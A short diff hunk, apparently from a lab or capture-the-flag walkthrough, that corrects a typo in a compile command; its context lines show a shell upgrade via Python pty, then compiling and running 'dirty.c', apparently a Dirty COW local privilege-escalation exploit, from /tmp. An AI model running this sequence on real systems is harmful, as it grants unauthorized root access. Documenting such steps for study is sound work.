@@ -60,7 +60,7 @@ shell
 python -c 'import pty; pty.spawn("/bin/bash")'
 cd /tmp
 ls
-gcc dirty.c -o explooit -lcrypt -lpthread
+gcc dirty.c -o exploit -lcrypt -lpthread
 ls
 chmod +x exploit
 ./exploit
